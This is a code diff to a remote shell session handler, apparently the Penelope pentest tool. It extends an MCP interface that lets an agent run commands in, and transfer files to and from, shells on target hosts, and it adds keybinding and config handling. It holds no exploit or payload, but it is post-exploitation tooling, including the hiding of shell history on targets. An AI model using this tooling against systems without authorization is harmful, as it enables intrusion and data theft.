+	def _bool_arg(args, key, default):
+		value = args.get(key, default)
+		if isinstance(value, str):
+			return value.strip().lower() not in ('', '0', 'false', 'no', 'off')
+		return bool(value)
+
+	@staticmethod
+	def _persistent(s, probe=False):
+		if s.OS != 'Unix' or s.agent or s.type == 'PTY':
+			return True
+		if s._has_persistent_shell is not None:
+			return bool(s._has_persistent_shell)
+		if not probe:
+			return None
+		return bool(s.has_persistent_shell)
+
 	def _tool_call(self, name, args):
 		"""Execute one MCP tool against live sessions. Raises ValueError on bad input."""
 		if name == 'list_sessions':
-			return {'sessions': [{'id': s.id, 'name': s.name, 'ip': s.ip, 'port': s.port,
-				'OS': s.OS, 'type': s.type, 'subtype': s.subtype, 'user': s.user, 'source': s.source}
-				for s in list(core.sessions.values())]}
+			refresh = self._bool_arg(args, 'refresh', False)
+			sessions = []
+			for s in list(core.sessions.values()):
+				if refresh and self._persistent(s):
+					try:
+						s.refresh_live_info()
+					except Exception as e:
+						logger.debug(f"MCP refresh_live_info failed for session {s.id}: {e}")
+				sessions.append({'id': s.id, 'name': s.name, 'ip': s.ip, 'port': s.port,
+					'OS': s.OS, 'type': s.type, 'subtype': s.subtype, 'user': s.user,
+					'source': s.source, 'agent': bool(s.agent),
+					'persistent_shell': self._persistent(s)})
+			return {'sessions': sessions}
 
 		if name == 'get_session_info':
 			s = self._require_session(args)
+			refresh = self._bool_arg(args, 'refresh', True)
+			if refresh and self._persistent(s):
+				try:
+					s.refresh_live_info()
+				except Exception as e:
+					logger.debug(f"MCP refresh_live_info failed for session {s.id}: {e}")
 			return {'id': s.id, 'name': s.name, 'ip': s.ip, 'port': s.port, 'OS': s.OS,
 				'type': s.type, 'subtype': s.subtype, 'user': s.user, 'source': s.source,
-				'hostname': s.hostname, 'system': s.system, 'arch': s.arch, 'cwd': s.cwd}
+				'hostname': s.hostname, 'system': s.system, 'arch': s.arch, 'cwd': s.cwd,
+				'agent': bool(s.agent), 'persistent_shell': self._persistent(s),
+				'pty_ready': bool(s.pty_ready), 'shell_pid': s.shell_pid}
 
 		if name == 'exec_in_session':
 			s = self._require_session(args)
@@ -6780,10 +7090,35 @@ class MCPServer:
 			cmd_len = len(cmd.encode())
 			if cmd_len > max_cmd:
 				raise ValueError(f'command too long ({cmd_len} bytes, max {max_cmd})')
-			result = s.exec(cmd, value=True)
+			mode = (args.get('mode') or 'session').lower()
+			if mode not in ('session', 'agent'):
+				raise ValueError("mode must be 'session' or 'agent'")
+			timeout = args.get('timeout')
+			if timeout is not None:
+				try:
+					timeout = float(timeout)
+				except (TypeError, ValueError):
+					raise ValueError('timeout must be a positive number')
+				if timeout <= 0:
+					raise ValueError('timeout must be a positive number')
+			else:
+				timeout = s.timeout_long
+			persistent = self._persistent(s, probe=True)
+			effective_mode = mode
+			if mode == 'session' and persistent:
+				s.mcp_executing = True
+				s._mcp_input_warned = False
+				try:
+					result = s.exec(cmd, value=True, agent_typing=True, timeout=timeout)
+				finally:
+					s.mcp_executing = False
+					s._mcp_input_warned = False
+			else:
+				effective_mode = 'agent' if mode == 'agent' else 'fallback'
+				result = s.exec(cmd, value=True, timeout=timeout)
 			if result is False or result is None:
-				return {'error': 'exec failed or session not ready'}
-			return {'output': result}
+				return {'error': 'exec failed or session not ready', 'mode': effective_mode}
+			return {'output': result, 'mode': effective_mode}
 
 		if name == 'kill_session':
 			s = self._require_session(args)
@@ -6795,21 +7130,43 @@ class MCPServer:
 			local_path = (args.get('local_path') or '').strip()
 			if not local_path:
 				raise ValueError('local_path is required')
-			if not s.agent and not s.has_persistent_shell:
+			if not self._persistent(s, probe=True):
 				return {'error': 'this shell runs each command in a fresh process; '
 					'file transfer needs a persistent shell. Run spawn first.'}
-			uploaded = s.upload(local_path, remote_path=args.get('remote_path') or None)
-			return {'uploaded': uploaded}
+			same_session = self._bool_arg(args, 'same_session', True)
+			remote_path = args.get('remote_path') or None
+			if same_session and s.OS == 'Unix':
+				s.mcp_executing = True
+				s._mcp_input_warned = False
+				try:
+					uploaded = s.upload(local_path, remote_path=remote_path, same_session=True)
+				finally:
+					s.mcp_executing = False
+					s._mcp_input_warned = False
+			else:
+				uploaded = s.upload(local_path, remote_path=remote_path)
+			return {'uploaded': uploaded, 'same_session': same_session}
 
 		if name == 'download_from_session':
 			s = self._require_session(args)
 			remote = (args.get('remote_path') or '').strip()
 			if not remote:
 				raise ValueError('remote_path is required')
-			if not s.agent and not s.has_persistent_shell:
+			if not self._persistent(s, probe=True):
 				return {'error': 'this shell runs each command in a fresh process; '
 					'file transfer needs a persistent shell. Run spawn first.'}
-			return {'downloaded': [str(p) for p in s.download(remote)]}
+			same_session = self._bool_arg(args, 'same_session', True)
+			if same_session and s.OS == 'Unix':
+				s.mcp_executing = True
+				s._mcp_input_warned = False
+				try:
+					downloaded = s.download(remote, same_session=True)
+				finally:
+					s.mcp_executing = False
+					s._mcp_input_warned = False
+			else:
+				downloaded = s.download(remote)
+			return {'downloaded': [str(p) for p in downloaded], 'same_session': same_session}
 
 		raise ValueError(f'unknown tool: {name}')
 
@@ -7411,7 +7768,248 @@ def listener_menu():
 	listener_menu.finishing.set()
 	return True
 
+KEY_NAMES = {
+	'enter': ('\r', 'Enter'),
+	'return': ('\r', 'Enter'),
+	'tab': ('\t', 'Tab'),
+	'esc': ('\x1b', 'Esc'),
+	'escape': ('\x1b', 'Esc'),
+	'backspace': ('\x7f', 'Backspace'),
+	'bs': ('\x7f', 'Backspace'),
+	'space': (' ', 'Space'),
+	'up': ('\x1b[A', 'Up'),
+	'down': ('\x1b[B', 'Down'),
+	'right': ('\x1b[C', 'Right'),
+	'left': ('\x1b[D', 'Left'),
+	'home': ('\x1b[H', 'Home'),
+	'end': ('\x1b[F', 'End'),
+	'pgup': ('\x1b[5~', 'PgUp'),
+	'pageup': ('\x1b[5~', 'PgUp'),
+	'pgdn': ('\x1b[6~', 'PgDn'),
+	'pagedown': ('\x1b[6~', 'PgDn'),
+	'insert': ('\x1b[2~', 'Insert'),
+	'ins': ('\x1b[2~', 'Insert'),
+	'delete': ('\x1b[3~', 'Delete'),
+	'del': ('\x1b[3~', 'Delete'),
+}
+
+FKEY_SEQUENCES = {
+	'f1': ('\x1bOP', ('\x1b[11~',)),
+	'f2': ('\x1bOQ', ('\x1b[12~',)),
+	'f3': ('\x1bOR', ('\x1b[13~',)),
+	'f4': ('\x1bOS', ('\x1b[14~',)),
+	'f5': ('\x1b[15~', ()),
+	'f6': ('\x1b[17~', ()),
+	'f7': ('\x1b[18~', ()),
+	'f8': ('\x1b[19~', ()),
+	'f9': ('\x1b[20~', ()),
+	'f10': ('\x1b[21~', ()),
+	'f11': ('\x1b[23~', ()),
+	'f12': ('\x1b[24~', ()),
+}
+
+CTRL_NAMES = {
+	'@': '\x00', ' ': '\x00',
+	'[': '\x1b', '\\': '\x1c', ']': '\x1d', '^': '\x1e', '_': '\x1f', '?': '\x7f',
+}
+
+_menu_keybindings = []
+
+def parse_keybinding(name):
+	"""Parse a human key name into (sequence: bytes, label: str, alternates: tuple)."""
+	if not isinstance(name, str) or not name.strip():
+		raise ValueError("empty key name")
+	raw = name.strip()
+	if len(raw) == 1:
+		return raw.encode('utf-8'), raw, ()
+	if raw.lower().startswith('raw:'):
+		seq = raw[4:].encode('utf-8')
+		return seq, raw[4:], ()
+	low = raw.lower()
+	if low in KEY_NAMES:
+		seq, label = KEY_NAMES[low]
+		return seq.encode('utf-8'), label, ()
+	if low in FKEY_SEQUENCES:
+		seq, alts = FKEY_SEQUENCES[low]
+		return seq.encode('utf-8'), low.upper(), tuple(a.encode('utf-8') for a in alts)
+	parts = [p.strip() for p in raw.split('+')]
+	if len(parts) == 1:
+		s = parts[0]
+		if len(s) == 1:
+			return s.encode('utf-8'), s, ()
+		if any(ord(c) < 32 for c in s) or s.startswith('\x1b'):
+			return s.encode('utf-8'), s, ()
+		raise ValueError(f"unknown key: {name!r}")
+	mods = [p.lower() for p in parts[:-1]]
+	key = parts[-1]
+	if not key and len(parts) >= 3:
+		key = '+'
+	ctrl = any(m in ('ctrl', 'c', 'control') for m in mods)
+	alt = any(m in ('alt', 'meta', 'm') for m in mods)
+	shift = any(m in ('shift', 's') for m in mods)
+	if len(key) == 1:
+		ch = key
+		if shift and ch.isalpha():
+			ch = ch.upper()
+		if ctrl:
+			up = ch.upper()
+			if up in CTRL_NAMES:
+				seq = CTRL_NAMES[up]
+			elif 'A' <= up <= 'Z':
+				seq = chr(ord(up) - 64)
+			else:
+				raise ValueError(f"unsupported Ctrl key: {name!r}")
+			label = f"Ctrl+{ch.upper()}"
+		else:
+			seq = ch
+			label = ch
+		if alt:
+			seq = '\x1b' + seq
+			label = ('Ctrl+' if ctrl else '') + f"Alt+{ch}"
+		return seq.encode('utf-8'), label, ()
+	key_low = key.lower()
+	if key_low in KEY_NAMES:
+		seq, label = KEY_NAMES[key_low]
+		if ctrl and key_low == 'space':
+			seq, label = '\x00', 'Ctrl+Space'
+		elif ctrl:
+			label = f"Ctrl+{label}"
+		if alt:
+			seq = '\x1b' + seq
+			label = ('Ctrl+' if ctrl else '') + f"Alt+{label}"
+		return seq.encode('utf-8'), label, ()
+	raise ValueError(f"unknown key: {name!r}")
+
+def _readline_keyseq(seq_bytes):
+	out = []
+	for b in seq_bytes:
+		c = chr(b)
+		if b == 0x1b:
+			out.append('\\e')
+		elif b == 0x0d:
+			out.append('\\C-m')
+		elif b == 0x0a:
+			out.append('\\C-j')
+		elif b == 0x09:
+			out.append('\\C-i')
+		elif b == 0x7f:
+			out.append('\\C-?')
+		elif 1 <= b <= 26:
+			out.append('\\C-' + chr(b + 96))
+		elif b == 0:
+			out.append('\\C-@')
+		elif b == 0x1c:
+			out.append('\\C-\\\\')
+		elif b == 0x1d:
+			out.append('\\C-]')
+		elif b == 0x1e:
+			out.append('\\C-^')
+		elif b == 0x1f:
+			out.append('\\C-_')
+		elif 0x20 <= b <= 0x7e:
+			out.append('\\' + c if c in '\\"' else c)
+		else:
+			out.append('\\x%02x' % b)
+	return ''.join(out)
+
+def _readline_macro(command):
+	cmd = command.rstrip('\r\n')
+	esc = cmd.replace('\\', '\\\\').replace('"', '\\"')
+	return esc + '\\C-m'
+
+def apply_keybindings(keybindings):
+	global _menu_keybindings
+	_menu_keybindings = []
+	if not isinstance(keybindings, dict):
+		return
+	detach = keybindings.get('detach') or keybindings.get('menu')
+	if detach:
+		try:
+			seq, label, alts = parse_keybinding(detach)
+			options.escape = {'sequence': seq, 'key': label, 'alternates': alts}
+			logger.debug(f"Detach keybinding set to {label}")
+		except ValueError as e:
+			logger.error(f"Invalid keybinding 'detach': {e}")
+	shortcuts = keybindings.get('menu_shortcuts')
+	if isinstance(shortcuts, dict):
+		if not readline:
+			logger.warning("Menu shortcuts need Python readline support; ignoring them")
+			return
+		for key_name, command in shortcuts.items():
+			if not isinstance(command, str) or not command.strip():
+				logger.error(f"Invalid menu shortcut command for {key_name!r}")
+				continue
+			try:
+				seq, label, _ = parse_keybinding(key_name)
+				keyseq = _readline_keyseq(seq)
+				macro = _readline_macro(command)
+				readline.parse_and_bind(f'"{keyseq}": "{macro}"')
+				_menu_keybindings.append((label, command))
+			except Exception as e:
+				logger.error(f"Invalid menu shortcut {key_name!r}: {e}")
+
+def config_path():
+	return options.basedir / "config.json"
+
+def load_config():
+	path = config_path()
+	if not path.exists():
+		return None
+	try:
+		st = os.stat(path)
+	except OSError as e:
+		logger.error(f"Cannot read {path}: {e}")
+		return None
+	if st.st_uid not in (os.getuid(), 0) or (st.st_mode & 0o022):
+		logger.error(f"Refusing to load {path}: writable by others or not owned by you "
+			f"(mode {oct(st.st_mode & 0o777)})")
+		return None
+	try:
+		with open(path, "r", encoding="utf-8") as f:
+			cfg = json.load(f)
+	except (OSError, ValueError) as e:
+		logger.error(f"Cannot parse {path}: {e}")
+		return None
+	if not isinstance(cfg, dict):
+		logger.error(f"Invalid config in {path}: expected a JSON object")
+		return None
+	opts = cfg.get('options')
+	if isinstance(opts, dict):
+		for key, value in opts.items():
+			if key not in options.__dict__:
+				logger.warning(f"Unknown option in {path}: {key!r}")
+				continue
+			try:
+				if key == 'escape':
+					if isinstance(value, str):
+						seq, label, alts = parse_keybinding(value)
+						value = {'sequence': seq, 'key': label, 'alternates': alts}
+					elif isinstance(value, dict):
+						v = dict(value)
+						if isinstance(v.get('sequence'), str):
+							v['sequence'] = v['sequence'].encode('utf-8')
+						if 'alternates' in v:
+							v['alternates'] = tuple(a.encode('utf-8') if isinstance(a, str) else a for a in v['alternates'])
+						value = v
+				setattr(options, key, value)
+			except Exception as e:
+				logger.error(f"Invalid value for option {key!r} in {path}: {e}")
+	apply_keybindings(cfg.get('keybindings') or {})
+	mcp_cfg = cfg.get('mcp')
+	if isinstance(mcp_cfg, dict):
+		if mcp_cfg.get('host') and not options.mcp_host:
+			options.mcp_host = str(mcp_cfg['host'])
+		if mcp_cfg.get('port') and not options.mcp_port:
+			try:
+				options.mcp_port = int(mcp_cfg['port'])
+			except (TypeError, ValueError):
+				logger.error(f"Invalid mcp.port in {path}")
+		if mcp_cfg.get('token') and not options.mcp_token:
+			options.mcp_token = str(mcp_cfg['token'])
+	return cfg
+
 def load_rc():
+	load_config()
 	RC = Path(options.basedir / "peneloperc")
 	try:
 		st = os.stat(RC)
@@ -7451,6 +8049,7 @@ class Options:
 		self.single_session = False
 		self.no_attach = False
 		self.no_upgrade = False
+		self.no_standalone_python = False
 		self.keep_history = False
 		self.keep_bracketed_paste = False
 		self.debug = False
@@ -7607,6 +8206,7 @@ def main():
 	misc.add_argument("-ms", "--max-sessions", help="Max active sessions per host (default 5, 0 = reject all new)", type=int, metavar='')
 	misc.add_argument("-C", "--no-attach", help="Do not auto-attach on new sessions", action="store_true")
 	misc.add_argument("-U", "--no-upgrade", help="Disable shell auto-upgrade", action="store_true")
+	misc.add_argument("--no-standalone-python", help="Do not offer to download standalone Python when the target has no Python", action="store_true")
 	misc.add_argument("--keep-bracketed-paste", help="Do not strip bracketed paste markers (\\x1b[200~ / \\x1b[201~) from pasted input in Raw sessions", action="store_true")
 	misc.add_argument("-H", "--keep-history", help="Keep target shell history (do not set HISTFILE=/dev/null)", action="store_true")
 	misc.add_argument("-O", "--oscp-safe", help="Enable OSCP-safe mode", action="store_true")
